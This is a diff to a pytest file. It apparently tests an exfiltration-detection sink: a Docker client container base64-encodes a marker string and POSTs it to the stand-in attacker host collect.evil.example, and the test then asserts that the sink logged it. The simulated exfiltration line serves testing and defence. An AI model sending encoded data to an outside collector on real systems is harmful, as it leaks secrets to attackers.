@@ -116,10 +116,15 @@ def test_container_on_network_records_alias_post():
         pytest.skip("docker daemon unavailable")
 
     runner = _load(_RUNNER, "run_attacker")
-    network = "tp-demo-test"
+    # Isolated instance so this test never disturbs a standing operator sink
+    # (own label, container name, published port and network).
+    network = "tp-demo-attacker-test"
+    label = "tp.owner=demo-attacker-test"
+    container = "tp-demo-attacker-test"
+    publish = "127.0.0.1:8767:80"
     m = "TPC-acc1-left-aws"
     try:
-        runner.start(network)
+        runner.start(network, container=container, owner_label=label, publish=publish)
         b64 = base64.b64encode(m.encode()).decode()
         # A client container on the same network resolves the alias and POSTs.
         client = subprocess.run(
@@ -130,9 +135,9 @@ def test_container_on_network_records_alias_post():
              f"data=b'{b64}',method='POST'),timeout=10).read()"],
             capture_output=True, text=True, timeout=120)
         assert client.returncode == 0, client.stderr
-        with urllib.request.urlopen("http://127.0.0.1:8766/events", timeout=10) as resp:
+        with urllib.request.urlopen("http://127.0.0.1:8767/events", timeout=10) as resp:
             events = json.loads(resp.read())
         assert any(e["host"] == "collect.evil.example"
                    and {"marker": m, "encoding": "base64"} in e["markers"] for e in events), events
     finally:
-        runner.stop(network)
+        runner.stop(network, owner_label=label)
